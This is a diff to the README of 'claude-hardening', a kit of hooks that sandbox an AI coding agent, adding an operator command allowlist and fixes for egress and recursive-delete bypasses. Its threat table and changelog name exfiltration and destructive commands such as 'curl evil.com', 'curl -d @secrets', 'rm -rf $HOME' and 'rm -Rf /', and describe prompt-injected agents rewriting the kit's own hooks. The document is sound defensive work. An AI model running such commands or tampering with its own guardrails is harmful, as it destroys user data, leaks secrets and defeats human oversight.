@@ -135,7 +135,7 @@ Requires Node.js 18+. Bubblewrap recommended: `sudo apt install bubblewrap`
 npm test
 ```
 
-Runs 184 tests covering every hook — sandbox rewrites, network and PID namespace isolation, MCP param inspection, hardening-kit self-protection, hash-chained audit log, DoH provider warnings, expanded destructive and credential coverage, the operator CLI (test-domain + allow-domain), pass/fail rules, edge cases, and allow-list behavior.
+Runs 201 tests covering every hook — sandbox rewrites, network and PID namespace isolation, schemeless/uppercase-scheme egress, `rm` indirection (variable, subshell, reversed-flag, capital-R targets), the operator command-allowlist and its tamper protection, MCP param inspection, hardening-kit self-protection, hash-chained audit log, DoH provider warnings, expanded destructive and credential coverage, the operator CLI (test-domain + allow-domain + allow-command), pass/fail rules, edge cases, and allow-list behavior.
 
 ## Files
 
@@ -153,6 +153,7 @@ claude-hardening/
 ├── scripts/
 │   ├── test-domain.js               # CLI: check whether a domain would be allowed
 │   ├── allow-domain.js              # CLI: add a domain to network-allowlist.json
+│   ├── allow-command.js             # CLI: trust a command in command-allowlist.json
 │   ├── lib/
 │   │   └── domain-match.js          # Shared domain-matching logic (used by both CLIs)
 │   └── verify-audit.js              # CLI: walk audit log chain, report tampering
@@ -163,10 +164,11 @@ claude-hardening/
 ├── templates/
 │   └── CLAUDE.md                    # Behavioral guardrails for agents
 ├── tests/
-│   └── run-tests.js                 # 170 tests across all hooks
+│   └── run-tests.js                 # 201 tests across all hooks
 ├── network-allowlist.example.json   # Default trusted domains
 ├── file-access-policy.example.json  # File access + sandbox policy template
 ├── mcp-policy.example.json          # MCP allow/block lists template
+├── command-allowlist.example.json   # Operator-trusted commands template
 ├── settings.example.json            # Example settings.json with all hooks
 ├── package.json                     # npm test + verify-audit entry points
 ├── install.sh                       # Installer script
@@ -192,6 +194,7 @@ After install, your `~/.claude/` will contain:
 ├── network-allowlist.json
 ├── file-access-policy.json
 ├── mcp-policy.json
+├── command-allowlist.json           # Operator-trusted commands (starts empty)
 ├── audit.log                        # Created on first session
 └── settings.json
 ```
@@ -303,10 +306,32 @@ Both modes are enforced at the OS level via bubblewrap. Shell indirection, varia
 
 ## When commands get blocked
 
-The agent sees the block message and tells you what happened. You have two options:
+The agent sees the block message and tells you what happened. You decide — the
+kit never restricts you, only the agent. There are three ways to say "that's
+fine," from least to most persistent:
 
-1. **Run it yourself** — type `! <command>` in Claude Code to execute it as the human operator
-2. **Add to allowlist** — if it's a legitimate network domain, add it to `network-allowlist.json`
+1. **Run it once, yourself** — type `! <command>` in Claude Code. Bang-commands
+   execute as *you*, the human operator, and the hooks don't fire on them. This
+   is the zero-config "go for it" for a one-off. Output still lands in the
+   session.
+2. **Trust a specific command persistently** — add it to the
+   **command-allowlist** so the agent may run that exact command (or a pattern)
+   from now on:
+   ```bash
+   allow-command 'rm -rf $BUILD_DIR'                    # exact command
+   allow-command --pattern '^make (clean|distclean)$'   # regex
+   ```
+   `deny-destructive` and `network-egress` then let it through, overriding even
+   a hard block. See [Operator CLI: trusting a command](#operator-cli-trusting-a-command).
+3. **Add a trusted network domain** — for legitimate egress, add the domain to
+   `network-allowlist.json` (or `allow-domain example.com`). Broader than a
+   single command; keep it minimal.
+
+> **Why you can't just tell the agent to add it:** the command-allowlist,
+> network-allowlist, and policy files are write-protected from the agent on
+> every tool surface (Bash, file tools, MCP). Only you — editing the file
+> directly or via `!`-run CLI — can add a trust entry. That's the whole point:
+> a prompt-injected agent must not be able to authorize its own command.
 
 Example block message the agent sees:
 ```
@@ -339,7 +364,7 @@ The table below is the operational summary.
 | Direct commits to main/master | Yes | git-guard |
 | Shell-RC tampering (`>> ~/.bashrc`, `crontab -e`) | Yes (v0.3.0) | deny-destructive |
 | Permissive chmod / chown on system paths | Yes (v0.3.0) | deny-destructive |
-| Data exfiltration via curl/wget | Yes | network-egress |
+| Data exfiltration via curl/wget (incl. schemeless `curl evil.com`, uppercase `HTTPS://`, dynamic `curl $URL`) | Yes | network-egress (regex tier — keep the allowlist tight) |
 | Raw socket connections (netcat) | Yes | network-egress |
 | SSH/SCP to unknown hosts | Yes | network-egress |
 | Dynamic/variable URLs | Yes | network-egress |
@@ -357,7 +382,9 @@ The table below is the operational summary.
 | Exfiltration via MCP web/db/notion tools | Yes | mcp-guard (URL allowlist + secret scan on params) |
 | Embedded secret in MCP tool with unusual param name | Yes (v0.3.0) | mcp-guard scans every string value of length ≥ 16 regardless of key name |
 | Destructive SQL via MCP execute_sql | Yes (configurable) | mcp-guard `blockTools` regex |
-| **Meta-attack**: agent rewrites kit's own hooks or policy files | Yes (v0.3.0) | file-access blocks Read/Write/Edit on `~/.claude/scripts/hooks/`, policy JSONs, `audit.log`; sandbox-exec tmpfs/ro-binds them inside bwrap |
+| **Meta-attack**: agent rewrites kit's own hooks or policy files | Yes (v0.3.0, MCP surface v0.4.0) | file-access blocks Read/Write/Edit on `~/.claude/scripts/hooks/`, policy JSONs, `command-allowlist.json`, `audit.log`; sandbox-exec tmpfs/ro-binds them inside bwrap; mcp-guard blocks the same paths on MCP file tools |
+| Recursive delete via variable/subshell target (`rm -rf $HOME`, `"$(pwd)"`) in default standard mode | Yes (v0.4.0) | deny-destructive (variable/substitution targets are warn-stopped; strict mode's read-only FS is still the strongest backstop) |
+| Operator wants to trust a specific blocked command | By design | command-allowlist (`allow-command`) — write-protected so only the human can add entries; `!` for one-offs |
 | Audit log tampering (post-hoc edit to cover tracks) | Tamper-evident | audit-log SHA-256 chain; `npm run verify-audit` detects mutation/deletion/reorder |
 | Session audit trail | Yes | audit-log (hash-chained JSONL) |
 | Exfiltration through allowlisted destinations (`curl -d @secrets api.github.com`) | No | Allowlist gates destinations, not content. Keep allowlist minimal. |
@@ -497,13 +524,53 @@ npm run test-domain -- api.foo.com
 npm run allow-domain -- --yes api.foo.com
 ```
 
+## Operator CLI: trusting a command
+
+<a name="operator-cli-trusting-a-command"></a>
+
+When the agent keeps hitting the same legitimate-but-blocked command and `!`
+every time gets old, add it to the **command-allowlist**
+(`~/.claude/command-allowlist.json`). `deny-destructive` and `network-egress`
+consult it and pass a command that matches — overriding even a hard block.
+
+```bash
+node ~/.claude/scripts/allow-command.js 'rm -rf $BUILD_DIR'
+node ~/.claude/scripts/allow-command.js --pattern '^terraform (plan|apply)\b'
+node ~/.claude/scripts/allow-command.js --list
+```
+
+| Flag | Effect |
+|---|---|
+| `-p`, `--pattern` | Treat the argument as a JS regex tested against the command |
+| `-l`, `--list` | Show current entries and exit |
+| `-y`, `--yes` | Skip confirmation |
+| `--dry-run` | Show the plan; write nothing |
+
+- **Exact entries** (`allowedCommands`) are matched after whitespace
+  normalization. This is the safe default — the agent can't parameterize around
+  a literal string.
+- **Patterns** (`allowedPatterns`) are raw regex. Powerful and dangerous: a
+  loose pattern like `curl` is a blanket hole. Anchor with `^` and keep them
+  tight.
+
+The file is backed up to `command-allowlist.json.bak.<timestamp>` before each
+write, and it is write-protected from the agent on every surface — so only you
+can populate it. Recommended alias:
+
+```bash
+alias allow-command='node ~/.claude/scripts/allow-command.js'
+```
+
+Prefer `! <command>` for a genuine one-off; reach for the allowlist only when
+the command recurs and you've decided it's safe.
+
 ## Roadmap
 
 Ideas under consideration for future releases. See [CHANGELOG.md](CHANGELOG.md)
 for full release history and [THREAT_MODEL.md](THREAT_MODEL.md) for the
 explicit coverage statement.
 
-### v0.4.0 (under consideration)
+### v0.5.0 (under consideration)
 
 **Rate limiting** — detect repeated blocked attempts within a session. If an agent hammers a blocked command pattern (e.g., retrying `sudo` or probing different exfiltration domains), escalate from a per-call block to a session-level warning or halt. Useful for catching prompt injection loops that brute-force past individual denials.
 
@@ -516,6 +583,26 @@ explicit coverage statement.
 **Tool response scanning** — currently the kit gates inputs. A `PostToolUse` scanner could check tool *responses* for secrets the agent has just pulled from external systems, flagging when a credential is in flight regardless of how it got there.
 
 **macOS sandbox profile** — port the bwrap-equivalent isolation to Apple's native sandboxing mechanism so macOS users get OS-level protection, not just the regex tier.
+
+### Done in v0.4.0
+
+- ✅ **network-egress schemeless / uppercase-scheme / dynamic-target fix** —
+  `curl evil.com`, `curl HTTPS://evil.com`, and `curl $URL` no longer slip the
+  egress check. Bare hostnames are extracted for curl/wget (with a
+  file-extension filter to avoid misreading `--cacert ca.pem` as a host),
+  schemes match case-insensitively, and unresolvable dynamic targets are
+  blocked.
+- ✅ **deny-destructive indirection fix** — `rm -rf $HOME`, `rm -rf "$(pwd)"`,
+  `rm --force --recursive` (reversed long flags), and `rm -Rf /` (capital-R
+  recursive) are now caught; the variable/substitution form is a warn-stop
+  anchored to the immediate target so benign commands don't false-positive.
+- ✅ **Operator command-allowlist** (`command-allowlist.json` +
+  `scripts/allow-command.js`) — persistently trust a specific blocked command
+  (exact or regex). Write-protected on every surface so only the operator can
+  add entries. `! <command>` remains the one-off path.
+- ✅ **MCP meta-attack closure** — `mcp-guard` now blocks MCP file tools from
+  writing the kit's own config files and audit log, closing the gap where the
+  Bash/file surfaces were protected but the MCP surface was not.
 
 ### Done in v0.3.1
 
